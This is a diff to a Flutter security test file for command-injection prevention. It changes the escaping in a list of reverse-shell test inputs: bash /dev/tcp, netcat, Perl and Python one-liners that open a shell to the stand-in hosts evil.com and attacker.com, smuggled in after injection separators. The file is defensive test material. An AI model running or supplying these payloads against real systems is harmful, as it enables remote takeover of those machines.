@@ -1,6 +1,7 @@
 /// test/security/command_injection_test.dart
 /// 
 /// Tests for command injection attack prevention
+library;
 import 'package:flutter_test/flutter_test.dart';
 import 'package:freak_flix/utils/input_validation.dart';
 import '../helpers/security_test_helpers.dart';
@@ -354,8 +355,8 @@ void main() {
         final reverseShellAttacks = [
           'user| bash -i >& /dev/tcp/evil.com/4444 0>&1',
           'name&& nc -e /bin/sh attacker.com 4444',
-          'input`perl -e "use Socket; \$p=fork; exit if(\$p); socket(S,2,1,6); connect(S,sockaddr_in(4444,inet_aton(\"evil.com\")); open(STDIN,\">&S\"); open(STDOUT,\">&S\"); open(STDERR,\">&S\"); exec(\"/bin/sh -i\");"`',
-          'filename; python -c "import os,socket,subprocess;s=socket.socket();s.connect((\"evil.com\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])"',
+          'input`perl -e "use Socket; \$p=fork; exit if(\$p); socket(S,2,1,6); connect(S,sockaddr_in(4444,inet_aton("evil.com")); open(STDIN,">&S"); open(STDOUT,">&S"); open(STDERR,">&S"); exec("/bin/sh -i");"`',
+          'filename; python -c "import os,socket,subprocess;s=socket.socket();s.connect(("evil.com",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])"',
         ];
         
         for (final attack in reverseShellAttacks) {
